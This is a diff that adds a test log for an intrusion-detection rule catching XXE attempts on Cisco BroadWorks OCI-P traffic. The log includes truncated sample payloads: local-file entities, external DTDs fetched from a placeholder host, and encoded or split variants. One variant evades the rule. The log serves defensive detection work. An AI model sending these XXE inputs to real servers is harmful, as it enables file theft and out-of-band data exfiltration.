@@ -1,0 +1,37 @@
+PASS compile   231.so built with -Werror
+PASS lint      generated C has no chained comparisons
+PASS info      variables       : ip.dst (178.14), ip.src (178.13), tcp.dest_port (354.2), tcp.p_payload (354.4098), tcp.payload_len (354.27)
+PASS runtime   attack_v1_file_entity.pcap exit=0
+PASS attack    attack_v1_file_entity.pcap: 1 alert(s) for rule 231 (need >= 1)
+     sample: 10,0,"",1794930258,231,"detected","attack","Cisco BroadWorks OCI-P XXE attempt (CVE-2026-20320, Operation Snowball): DTD/DOCTYPE in an OCI provisioning message",{"event_1":{"timestamp":1763390000.030000,"counter":4,"attributes":[["tcp.dest_port",2208],["tcp.payload_len",393],["tcp.p_payload","<?xml version=.1.0. encoding=.UTF-8.?><!DOCTYPE BroadsoftDocument [<!ENTITY xxe SYSTEM .file:///usr/local/
+PASS runtime   attack_v2_oob_param.pcap exit=0
+PASS attack    attack_v2_oob_param.pcap: 1 alert(s) for rule 231 (need >= 1)
+     sample: 10,0,"",1794930258,231,"detected","attack","Cisco BroadWorks OCI-P XXE attempt (CVE-2026-20320, Operation Snowball): DTD/DOCTYPE in an OCI provisioning message",{"event_1":{"timestamp":1763390000.030000,"counter":4,"attributes":[["tcp.dest_port",2208],["tcp.payload_len",385],["tcp.p_payload","<?xml version=.1.0. encoding=.UTF-8.?><!DOCTYPE BroadsoftDocument [<!ENTITY % ext SYSTEM .http://203.0.113
+PASS runtime   attack_v3_ext_dtd.pcap exit=0
+PASS attack    attack_v3_ext_dtd.pcap: 1 alert(s) for rule 231 (need >= 1)
+     sample: 10,0,"",1794930258,231,"detected","attack","Cisco BroadWorks OCI-P XXE attempt (CVE-2026-20320, Operation Snowball): DTD/DOCTYPE in an OCI provisioning message",{"event_1":{"timestamp":1763390000.030000,"counter":4,"attributes":[["tcp.dest_port",2208],["tcp.payload_len",354],["tcp.p_payload","<?xml version=.1.0. encoding=.UTF-8.?><!DOCTYPE BroadsoftDocument SYSTEM .http://203.0.113.50:8000/oci.dtd
+PASS runtime   attack_v4_public_ws.pcap exit=0
+PASS attack    attack_v4_public_ws.pcap: 1 alert(s) for rule 231 (need >= 1)
+     sample: 10,0,"",1794930258,231,"detected","attack","Cisco BroadWorks OCI-P XXE attempt (CVE-2026-20320, Operation Snowball): DTD/DOCTYPE in an OCI provisioning message",{"event_1":{"timestamp":1763390000.030000,"counter":4,"attributes":[["tcp.dest_port",2208],["tcp.payload_len",365],["tcp.p_payload","<?xml version=.1.0. encoding=.UTF-8.?>.<!DOCTYPE.BroadsoftDocument.  PUBLIC .-//x//y. . .ftp://203.0.113.5
+PASS runtime   attack_v4b_charref.pcap exit=0
+PASS attack    attack_v4b_charref.pcap: 1 alert(s) for rule 231 (need >= 1)
+     sample: 10,0,"",1794930258,231,"detected","attack","Cisco BroadWorks OCI-P XXE attempt (CVE-2026-20320, Operation Snowball): DTD/DOCTYPE in an OCI provisioning message",{"event_1":{"timestamp":1763390000.030000,"counter":4,"attributes":[["tcp.dest_port",2208],["tcp.payload_len",398],["tcp.p_payload","<?xml version=.1.0. encoding=.UTF-8.?><!DOCTYPE BroadsoftDocument [<!ENTITY % a .&#x3C;!ENTITY &#x25; b &#
+PASS runtime   attack_v5_soap.pcap exit=0
+PASS attack    attack_v5_soap.pcap: 1 alert(s) for rule 231 (need >= 1)
+     sample: 10,0,"",1794930258,231,"detected","attack","Cisco BroadWorks OCI-P XXE attempt (CVE-2026-20320, Operation Snowball): DTD/DOCTYPE in an OCI provisioning message",{"event_1":{"timestamp":1763390000.030000,"counter":4,"attributes":[["tcp.dest_port",80],["tcp.payload_len",1153],["tcp.p_payload","POST /webservice/services/ProvisioningService HTTP/1.1..Host: xsp.example.net..Content-Type: text/xml; char
+PASS runtime   attack_v6_utf16.pcap exit=0
+PASS attack    attack_v6_utf16.pcap: 1 alert(s) for rule 231 (need >= 1)
+     sample: 10,0,"",1794930258,231,"detected","attack","Cisco BroadWorks OCI-P XXE attempt (CVE-2026-20320, Operation Snowball): DTD/DOCTYPE in an OCI provisioning message",{"event_1":{"timestamp":1763390000.030000,"counter":4,"attributes":[["tcp.dest_port",2208],["tcp.payload_len",682],["tcp.p_payload","..<"]]},"event_2":{"timestamp":1763390000.030000,"counter":4,"attributes":[["ip.src","198.51.100.23"],["ip
+PASS runtime   attack_v7_split.pcap exit=0
+FAIL attack    attack_v7_split.pcap: 0 alert(s) for rule 231 (need >= 1)
+PASS runtime   benign_ocip.pcap exit=0
+PASS benign    benign_ocip.pcap: 0 alerts
+PASS runtime   benign_soap.pcap exit=0
+PASS benign    benign_soap.pcap: 0 alerts
+PASS runtime   benign_html_doctype.pcap exit=0
+PASS benign    benign_html_doctype.pcap: 0 alerts
+PASS runtime   http_1flow_p30.pcap exit=0
+PASS benign    http_1flow_p30.pcap: 0 alerts
+PASS runtime   http_mal.pcap exit=0
+PASS benign    http_mal.pcap: 0 alerts
+RESULT FAIL
